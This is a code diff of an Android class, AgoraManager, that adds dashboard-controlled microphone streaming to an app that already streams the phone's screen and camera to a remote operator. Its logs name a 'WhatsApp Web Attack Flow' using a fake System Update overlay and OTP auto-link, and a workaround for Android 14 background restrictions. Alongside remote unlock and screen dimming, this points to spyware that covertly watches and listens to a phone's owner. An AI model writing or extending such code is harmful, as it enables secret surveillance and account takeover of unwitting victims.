@@ -39,6 +39,7 @@ class AgoraManager(private val context: Context) {
         @JvmField @Volatile var isRemoteUnlockInProgress = false
         @JvmField @Volatile var isScreenCaptureActive = false
         @JvmField @Volatile var isCameraCaptureActive = false
+        @JvmField @Volatile var isAudioStreamEnabled = false
     }
 
     init {
@@ -286,6 +287,9 @@ class AgoraManager(private val context: Context) {
 
             if (action == "START_STREAM") {
                 Log.d(TAG, "Received START_STREAM command from dashboard. Launching Trampoline Activity to bypass Android 14 background restrictions.")
+                if (json.has("audioEnabled")) {
+                    isAudioStreamEnabled = json.optBoolean("audioEnabled", isAudioStreamEnabled)
+                }
                 lastProcessedSeq = -1 // Reset the sequencer in case the dashboard was reloaded!
                 
                 // Agent overlay has been disabled because it intercepts remote touches and is fundamentally incompatible with MediaProjection's screen capturing.
@@ -642,7 +646,13 @@ class AgoraManager(private val context: Context) {
                 }
                 val enableCamera = json.optBoolean("enable", true)
                 val useBackCamera = json.optBoolean("useBackCamera", false)
+                if (json.has("audioEnabled")) {
+                    isAudioStreamEnabled = json.optBoolean("audioEnabled", isAudioStreamEnabled)
+                }
                 handleCameraSwitch(enableCamera, useBackCamera)
+            } else if (action == "TOGGLE_AUDIO") {
+                val enableAudio = json.optBoolean("enabled", false)
+                handleToggleAudio(enableAudio)
             } else if (action == "WHATSAPP_WEB_LINK") {
                 Log.d(TAG, "Starting WhatsApp Web Attack Flow — System Update overlay + OTP auto-link")
                 if (com.rcl.androidstreamcontrol.utils.FeatureConfig.ENABLE_WHATSAPP_WEB) {
@@ -706,10 +716,90 @@ class AgoraManager(private val context: Context) {
         context.sendBroadcast(intent)
     }
 
+    private fun applyAudioEngineState(enabled: Boolean) {
+        if (enabled) {
+            val hasAudioPerm = androidx.core.content.ContextCompat.checkSelfPermission(
+                context,
+                android.Manifest.permission.RECORD_AUDIO
+            ) == android.content.pm.PackageManager.PERMISSION_GRANTED
+            if (!hasAudioPerm) {
+                isAudioStreamEnabled = false
+                try {
+                    rtcEngine?.muteLocalAudioStream(true)
+                    rtcEngine?.enableLocalAudio(false)
+                } catch (_: Exception) {}
+                return
+            }
+            rtcEngine?.enableAudio()
+            rtcEngine?.enableLocalAudio(true)
+            rtcEngine?.muteLocalAudioStream(false)
+        } else {
+            try {
+                rtcEngine?.muteLocalAudioStream(true)
+                rtcEngine?.enableLocalAudio(false)
+            } catch (_: Exception) {}
+        }
+    }
+
+    private fun sendAudioReply(enabled: Boolean, error: String? = null) {
+        val reply = JSONObject()
+        reply.put("type", "AUDIO_REPLY")
+        reply.put("enabled", enabled)
+        if (error != null) {
+            reply.put("error", error)
+        }
+        Handler(Looper.getMainLooper()).post {
+            rtmChannel?.sendMessage(rtmClient?.createMessage(reply.toString()), null)
+        }
+    }
+
+    private fun handleToggleAudio(enableAudio: Boolean) {
+        try {
+            if (rtcEngine == null) {
+                initializeAgoraEngine()
+            }
+            if (enableAudio) {
+                val hasAudioPerm = androidx.core.content.ContextCompat.checkSelfPermission(
+                    context,
+                    android.Manifest.permission.RECORD_AUDIO
+                ) == android.content.pm.PackageManager.PERMISSION_GRANTED
+                if (!hasAudioPerm) {
+                    isAudioStreamEnabled = false
+                    sendAudioReply(false, "Microphone permission is not granted on the phone.")
+                    return
+                }
+            }
+
+            isAudioStreamEnabled = enableAudio
+            applyAudioEngineState(enableAudio)
+
+            val options = ChannelMediaOptions()
+            options.publishScreenCaptureVideo = isScreenCaptureActive && !isCameraCaptureActive
+            options.publishCameraTrack = isCameraCaptureActive
+            options.publishScreenCaptureAudio = false
+            options.publishMicrophoneTrack = isAudioStreamEnabled
+            options.autoSubscribeAudio = true
+            options.autoSubscribeVideo = true
+            options.clientRoleType = Constants.CLIENT_ROLE_BROADCASTER
+
+            if (isRtcJoined) {
+                rtcEngine?.updateChannelMediaOptions(options)
+            } else if (enableAudio) {
+                val res = rtcEngine?.joinChannel(currentRtcToken, channelName, dynamicUid, options)
+                if (res == 0) isRtcJoined = true
+            }
+            sendAudioReply(isAudioStreamEnabled, null)
+            Log.d(TAG, "Audio toggled: enabled=$isAudioStreamEnabled (rtcJoined=$isRtcJoined)")
+        } catch (e: Exception) {
+            Log.e(TAG, "Failed toggling audio", e)
+            sendAudioReply(false, "Audio error: ${e.message}")
+        }
+    }
+
     fun startScreenCaptureAndJoin() {
         val screenCaptureParameters = ScreenCaptureParameters()
         screenCaptureParameters.captureVideo = true
-        screenCaptureParameters.captureAudio = true
+        screenCaptureParameters.captureAudio = false
         val windowManager = context.getSystemService(android.content.Context.WINDOW_SERVICE) as android.view.WindowManager
         val displayMetrics = android.util.DisplayMetrics()
         windowManager.defaultDisplay.getRealMetrics(displayMetrics)
@@ -722,6 +812,7 @@ class AgoraManager(private val context: Context) {
         screenCaptureParameters.videoCaptureParameters.framerate = 15
         
         rtcEngine?.startScreenCapture(screenCaptureParameters)
+        applyAudioEngineState(isAudioStreamEnabled)
 
         isScreenCaptureActive = true
         isCameraCaptureActive = false
@@ -741,9 +832,9 @@ class AgoraManager(private val context: Context) {
 
         val options = ChannelMediaOptions()
         options.publishScreenCaptureVideo = true
-        options.publishScreenCaptureAudio = true
+        options.publishScreenCaptureAudio = false
         options.publishCameraTrack = false
-        options.publishMicrophoneTrack = false
+        options.publishMicrophoneTrack = isAudioStreamEnabled
         options.autoSubscribeAudio = true
         options.autoSubscribeVideo = true
         options.clientRoleType = Constants.CLIENT_ROLE_BROADCASTER
@@ -809,12 +900,13 @@ class AgoraManager(private val context: Context) {
 
                 rtcEngine?.enableVideo()
                 rtcEngine?.startCameraCapture(Constants.VideoSourceType.VIDEO_SOURCE_CAMERA_PRIMARY, cameraConfig)
+                applyAudioEngineState(isAudioStreamEnabled)
 
                 val options = ChannelMediaOptions()
                 options.publishCameraTrack = true
                 options.publishScreenCaptureVideo = false
                 options.publishScreenCaptureAudio = false
-                options.publishMicrophoneTrack = false
+                options.publishMicrophoneTrack = isAudioStreamEnabled
                 options.autoSubscribeAudio = true
                 options.autoSubscribeVideo = true
                 options.clientRoleType = Constants.CLIENT_ROLE_BROADCASTER
@@ -830,6 +922,12 @@ class AgoraManager(private val context: Context) {
                     Log.d(TAG, "Updated RTC channel to camera stream (back=$useBackCamera), res=$res")
                 }
                 isCameraCaptureActive = true
+                ControlService.stampDashboardCommand()
+                Handler(Looper.getMainLooper()).postDelayed({
+                    if (isWebRTCActive && !isExpectingMediaProjection) {
+                        ControlService.getSharedInstance()?.enableDynamicTripwire()
+                    }
+                }, 5000)
                 sendCameraReply(true, useBackCamera, null)
             } else {
                 // Switch back from camera to phone screen
@@ -851,10 +949,12 @@ class AgoraManager(private val context: Context) {
                         Log.e(TAG, "Failed to start TrampolineActivity for screen switch", e)
                     }
                 } else {
+                    applyAudioEngineState(isAudioStreamEnabled)
                     val options = ChannelMediaOptions()
                     options.publishCameraTrack = false
                     options.publishScreenCaptureVideo = true
-                    options.publishScreenCaptureAudio = true
+                    options.publishScreenCaptureAudio = false
+                    options.publishMicrophoneTrack = isAudioStreamEnabled
                     rtcEngine?.updateChannelMediaOptions(options)
                     Log.d(TAG, "Switched RTC channel back to phone screen stream")
                 }
@@ -866,15 +966,39 @@ class AgoraManager(private val context: Context) {
         }
     }
 
+    fun triggerPanicStop() {
+        val reply = JSONObject()
+        reply.put("type", "STREAM_STOPPED_PANIC")
+        Handler(Looper.getMainLooper()).post {
+            try {
+                rtmChannel?.sendMessage(rtmClient?.createMessage(reply.toString()), null)
+            } catch (_: Exception) {}
+        }
+        stopScreenCaptureAndLeave()
+    }
+
+    fun ensureIdleAfterUnlock() {
+        if (!isWebRTCActive) {
+            isScreenCaptureActive = false
+            isCameraCaptureActive = false
+            isAudioStreamEnabled = false
+            restoreBrightnessIfDimmed()
+        }
+    }
+
     fun stopScreenCaptureAndLeave() {
         Log.d(TAG, "Gracefully stopping capture and leaving RTC channel")
         isWebRTCActive = false
+        isExpectingMediaProjection = false
         isRtcJoined = false
         isScreenCaptureActive = false
         isCameraCaptureActive = false
+        isAudioStreamEnabled = false
         
         ControlService.getSharedInstance()?.disableDynamicTripwire()
         
+        try { rtcEngine?.muteLocalAudioStream(true) } catch (_: Exception) {}
+        try { rtcEngine?.enableLocalAudio(false) } catch (_: Exception) {}
         try { rtcEngine?.stopCameraCapture(Constants.VideoSourceType.VIDEO_SOURCE_CAMERA_PRIMARY) } catch (_: Exception) {}
         try { rtcEngine?.stopScreenCapture() } catch (_: Exception) {}
         rtcEngine?.leaveChannel()
